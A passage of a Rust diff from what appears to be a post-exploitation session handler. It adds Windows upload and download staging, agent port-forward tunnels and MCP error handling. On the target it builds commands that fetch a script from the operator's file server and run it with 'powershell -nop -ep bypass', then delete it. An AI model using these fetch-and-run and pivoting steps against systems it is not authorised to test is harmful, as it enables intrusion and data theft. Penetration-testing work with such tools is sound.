+        app: &mut App,
+        items: &[String],
+        _dest: &std::path::Path,
+    ) -> (Option<String>, Option<WinStage>) {
+        if self.os != Some(Os::Windows) || self.agent {
+            return (None, None);
+        }
+        let remote_paths: Vec<String> = items
+            .iter()
+            .map(|p| p.trim_matches('"').to_string())
+            .collect();
+        let archive = format!(
+            "$env:TEMP\\{}.zip",
+            util::rand_alpha(10).unwrap_or_default()
+        );
+        let script = crate::transfer::windows::zip_script(&remote_paths, &archive);
+        let ps1 = match crate::transfer::windows::write_temp_file("ps1", &script) {
+            Ok(p) => p,
+            Err(e) => {
+                app.logger
+                    .error(&format!("download preparation failed: {e}"));
+                return (None, None);
+            }
+        };
+        let name = ps1
+            .file_name()
+            .map(|n| n.to_string_lossy().into_owned())
+            .unwrap_or_default();
+        let Some((url, server_id)) = self.serve_helper(app, &ps1) else {
+            app.logger.error("File server failed to start for download");
+            let _ = std::fs::remove_file(&ps1);
+            return (None, None);
+        };
+        let run =
+            format!("powershell -nop -ep bypass -File \"%TEMP%\\{name}\"&del \"%TEMP%\\{name}\"");
+        let cmd = crate::transfer::windows::fetch_and_run(&url, &name, &run);
+        (
+            Some(cmd),
+            Some(WinStage {
+                server_id,
+                temp_files: vec![ps1],
+            }),
+        )
+    }
+
+    /// Upload one prepared item to a Windows target via zip + batch script.
+    fn start_windows_upload(&mut self, app: &mut App, item: &UploadFile) -> bool {
+        let destination = self.current_task_remote_dir();
+        let zip_path = match crate::transfer::windows::pack_zip(std::slice::from_ref(item)) {
+            Ok(p) => p,
+            Err(e) => {
+                app.logger.error(&format!("upload packing failed: {e}"));
+                return false;
+            }
+        };
+        let bat_content = crate::transfer::windows::upload_bat("", "%TEMP%", &destination);
+        // The zip URL is only known once the server runs; pass a placeholder
+        // and rewrite it below.
+        let bat_path = match crate::transfer::windows::write_temp_file("bat", &bat_content) {
+            Ok(p) => p,
+            Err(e) => {
+                app.logger.error(&format!("upload preparation failed: {e}"));
+                let _ = std::fs::remove_file(&zip_path);
+                return false;
+            }
+        };
+        let Some(((zip_url, bat_url), server_id)) = self.serve_helpers(app, &zip_path, &bat_path)
+        else {
+            app.logger.error("File server failed to start for upload");
+            let _ = std::fs::remove_file(&zip_path);
+            let _ = std::fs::remove_file(&bat_path);
+            return false;
+        };
+        // Rewrite the batch with the real zip URL.
+        let bat_content = crate::transfer::windows::upload_bat(&zip_url, "%TEMP%", &destination);
+        if std::fs::write(&bat_path, bat_content).is_err() {
+            app.logger.error("upload preparation failed");
+            app.stop_file_server(server_id);
+            let _ = std::fs::remove_file(&zip_path);
+            let _ = std::fs::remove_file(&bat_path);
+            return false;
+        }
+        let bat_url = {
+            // The URL path is based on the file name, which did not change.
+            let name = bat_path
+                .file_name()
+                .map(|n| n.to_string_lossy().into_owned())
+                .unwrap_or_default();
+            let server = app.fileservers.get(&server_id);
+            match server.and_then(|s| {
+                s.items
+                    .iter()
+                    .find(|i| i.url_path.ends_with(&name))
+                    .map(|i| i.url_path.clone())
+            }) {
+                Some(path) => {
+                    let base = match bat_url.rfind('/') {
+                        Some(pos) => bat_url[..pos].to_string(),
+                        None => bat_url.clone(),
+                    };
+                    format!("{base}{path}")
+                }
+                None => bat_url,
+            }
+        };
+        let bat_name = bat_path
+            .file_name()
+            .map(|n| n.to_string_lossy().into_owned())
+            .unwrap_or_default();
+        let run = format!("\"%TEMP%\\{bat_name}\"&del \"%TEMP%\\{bat_name}\"");
+        let cmd = crate::transfer::windows::fetch_and_run(&bat_url, &bat_name, &run);
+        if let Some(TaskRun::Upload { stage, .. }) = self.current_task.as_mut() {
+            *stage = UploadStage::WinFetch {
+                server_id,
+                temp_files: vec![zip_path, bat_path],
+                destination,
+                filenames: vec![item.filename.clone()],
+            };
+        }
+        self.start_marker_exec(
+            app,
+            &cmd,
+            PendingKindTag::Task,
+            app.options.timeout_long,
+            MAX_CAPTURE,
+        );
+        true
+    }
+
+    /// Open a port forwarding tunnel: allocate three agent streams, send the
+    /// Python relay code, and register the routing entry.
+    pub fn open_portfwd_tunnel(
+        &mut self,
+        app: &mut App,
+        conn_id: u64,
+        rhost: &str,
+        rport: u16,
+        buf_size: usize,
+    ) -> std::result::Result<[u8; 2], String> {
+        if !self.agent {
+            return Err("agent is not deployed".to_string());
+        }
+        let stdin_id = self.next_stream_id();
+        let stdout_id = self.next_stream_id();
+        let stderr_id = self.next_stream_id();
+        let code = crate::portfwd::relay_code(rhost, rport, buf_size);
+        let frame = messenger::exec_frame(b'P', stdin_id, stdout_id, stderr_id, code.as_bytes())
+            .map_err(|e| format!("exec frame failed: {e}"))?;
+        self.send_tlv_frame(&frame);
+        self.portfwd_streams
+            .insert(u16::from_be_bytes(stdin_id), conn_id);
+        let _ = app;
+        Ok(stdin_id)
     }
 
     fn current_task_remote_dir(&self) -> String {
@@ -2210,13 +2961,23 @@ impl Session {
                         stage,
                         mcp,
                         uploaded,
+                        follow_up,
+                        ..
                     }) => {
-                        let UploadStage::Finalize {
-                            temp_path,
-                            dest_path,
-                            is_archive,
-                            remote_dir: rdir,
-                        } = stage;
+                        let (temp_path, dest_path, is_archive, rdir) = match stage {
+                            UploadStage::Finalize {
+                                temp_path,
+                                dest_path,
+                                is_archive,
+                                remote_dir: rdir,
+                            } => (temp_path, dest_path, is_archive, rdir),
+                            // Windows fetch stages never reach agent finalize.
+                            UploadStage::WinFetch { .. } => {
+                                self.current_task = None;
+                                self.drive_tasks(app);
+                                return;
+                            }
+                        };
                         let cmd = if is_archive {
                             format!(
                                 "tar xzf {} -C {} && rm -f {}",
@@ -2225,8 +2986,19 @@ impl Session {
                                 util::shell_quote(&temp_path)
                             )
                         } else {
+                            // Nested member paths need their parent directories.
+                            let parent = match dest_path.rsplit_once('/') {
+                                Some((d, _)) if !d.is_empty() => d.to_string(),
+                                _ => String::new(),
+                            };
+                            let mkdir = if parent.is_empty() {
+                                String::new()
+                            } else {
+                                format!("mkdir -p {} && ", util::shell_quote(&parent))
+                            };
                             format!(
-                                "mv -f {} {}",
+                                "{}mv -f {} {}",
+                                mkdir,
                                 util::shell_quote(&temp_path),
                                 util::shell_quote(&dest_path)
                             )
@@ -2243,6 +3015,8 @@ impl Session {
                             },
                             mcp,
                             uploaded,
+                            follow_up,
+                            stream: None,
                         });
                         Some(cmd)
                     }
@@ -2279,18 +3053,38 @@ impl Session {
                     stage,
                     mcp,
                     mut uploaded,
+                    follow_up,
+                    ..
                 }) = self.current_task.take()
                 {
-                    if matches!(stage, UploadStage::Finalize { .. }) {
-                        uploaded.push(format!(
-                            "{}/{}",
+                    if let UploadStage::Finalize {
+                        is_archive,
+                        remote_dir: rdir,
+                        ..
+                    } = stage
+                    {
+                        // Archives extract into the remote dir itself.
+                        if is_archive {
+                            uploaded.push(rdir);
+                        } else {
+                            uploaded.push(format!(
+                                "{}/{}",
+                                remote_dir,
+                                files
+                                    .get(index)
+                                    .map(|f| f.filename.clone())
+                                    .unwrap_or_default()
+                            ));
+                        }
+                        self.resume_upload(
+                            app,
+                            files,
                             remote_dir,
-                            files
-                                .get(index)
-                                .map(|f| f.filename.clone())
-                                .unwrap_or_default()
-                        ));
-                        self.resume_upload(app, files, remote_dir, index + 1, mcp, uploaded);
+                            index + 1,
+                            mcp,
+                            uploaded,
+                            follow_up,
+                        );
                     } else {
                         self.current_task = Some(TaskRun::Upload {
                             files,
@@ -2299,6 +3093,8 @@ impl Session {
                             stage,
                             mcp,
                             uploaded,
+                            follow_up,
+                            stream: None,
                         });
                     }
                 } else if let Some(TaskRun::ExecCollect { mcp }) = self.current_task.take() {
@@ -2315,6 +3111,7 @@ impl Session {
                     open_after,
                     mcp,
                     items,
+                    ..
                 }) = self.current_task.take()
                 {
                     self.finish_download(app, &out, &dest, open_after, mcp, &items);
@@ -2410,6 +3207,7 @@ impl Session {
         self.tasks.push_back(Task::UploadPrepared {
             files,
             remote_dir,
+            follow_up: None,
             mcp,
         });
     }
@@ -2420,6 +3218,40 @@ impl Session {
     }
 
     /// Cleanly close the session.
+    /// Complete every MCP pending attached to this session with an error
+    /// (called when the session is killed so MCP clients never hang).
+    pub fn fail_pending_mcp(&mut self, app: &mut App) {
+        let mut execs: Vec<McpPending> = Vec::new();
+        let mut uploads: Vec<McpPending> = Vec::new();
+        let mut downloads: Vec<McpPending> = Vec::new();
+        if let Some(run) = self.current_task.take() {
+            match run {
+                TaskRun::ExecCollect { mcp } => execs.push(mcp),
+                TaskRun::Upload { mcp, .. } => uploads.extend(mcp),
+                TaskRun::Download { mcp, .. } => downloads.extend(mcp),
+                _ => {}
+            }
+        }
+        let tasks: Vec<Task> = self.tasks.drain(..).collect();
+        for task in tasks {
+            match task {
+                Task::ExecCollect { mcp, .. } => execs.push(mcp),
+                Task::Upload { mcp, .. } => uploads.extend(mcp),
+                Task::Download { mcp, .. } => downloads.extend(mcp),
+                other => self.tasks.push_back(other),
+            }
+        }
+        for p in execs {
+            app.mcp_complete_exec(&p, Err("session was killed".to_string()));
+        }
+        for p in uploads {
+            app.mcp_complete_upload(&p, Err("session was killed".to_string()));
+        }
+        for p in downloads {
+            app.mcp_complete_download(&p, Err("session was killed".to_string()));
+        }
+    }
+
     pub fn shutdown(&mut self) {
         self.closed = true;
         let _ = self.socket.shutdown(Shutdown::Both);
